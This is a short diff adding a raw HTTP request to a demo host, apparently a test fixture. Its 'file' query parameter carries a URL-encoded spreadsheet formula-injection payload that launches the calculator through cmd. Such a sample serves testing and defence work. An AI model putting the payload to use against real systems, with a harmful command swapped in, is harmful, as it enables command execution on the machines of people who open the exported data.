@@ -1,0 +1,4 @@
+GET /a?file=@cmd|'%20/C%20calc'!A0 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
